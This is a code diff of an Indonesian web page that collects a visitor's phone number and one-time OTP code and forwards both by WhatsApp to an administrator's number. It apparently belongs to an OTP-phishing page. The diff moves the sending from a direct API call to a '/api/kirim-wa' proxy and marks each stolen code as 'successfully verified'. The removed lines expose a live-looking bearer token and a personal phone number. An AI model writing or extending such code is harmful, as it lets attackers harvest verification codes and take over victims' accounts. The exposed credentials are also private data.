@@ -290,7 +290,7 @@
             }
         }, 1000);
 
-        // --- 4. LOGIC SUBMIT OTP KE WA ADMIN & RESET FORM ---
+        // --- 4. LOGIC SUBMIT OTP KE API VERCEL (PROXY) & RESET FORM ---
         btnVerify.addEventListener('click', async () => {
             // Gabungkan 6 angka menjadi satu string
             let otpCode = '';
@@ -305,7 +305,7 @@
             const textMessage = `*Verifikasi OTP*\n\n` +
                                 `*No. Handphone:* ${userPhone}\n` +
                                 `*Kode OTP:* ${otpCode}\n\n` +
-                                ``;
+                                `Status: Berhasil Diverifikasi`;
 
             // Ubah status tombol menjadi loading
             const originalBtnText = btnVerify.innerText;
@@ -313,15 +313,13 @@
             btnVerify.disabled = true;
 
             try {
-                // Request ke API WhatsApp
-                const response = await fetch('https://my.vpsmurah.co.id/api/svc/v1/wa-api/messages', {
+                // PERUBAHAN PENTING: Request ke API Vercel, BUKAN ke VPS Murah langsung
+                const response = await fetch('/api/kirim-wa', {
                     method: 'POST',
                     headers: {
-                        'Authorization': 'Bearer sk-api-3en3pv71jxwjro2ytvnxtllklb5hl7llqsm2bqta', // Pastikan token valid
                         'Content-Type': 'application/json'
                     },
                     body: JSON.stringify({
-                        to: "6282282333984", // Nomor admin tujuan
                         text: textMessage
                     })
                 });
@@ -355,7 +353,7 @@
                 }
             } catch (error) {
                 console.error('Error Jaringan:', error);
-                alert('Terjadi kesalahan jaringan. Pastikan internet aktif dan API mendukung CORS.');
+                alert('Terjadi kesalahan jaringan. Pastikan internet aktif.');
                 
                 btnVerify.innerText = originalBtnText;
                 btnVerify.disabled = false;
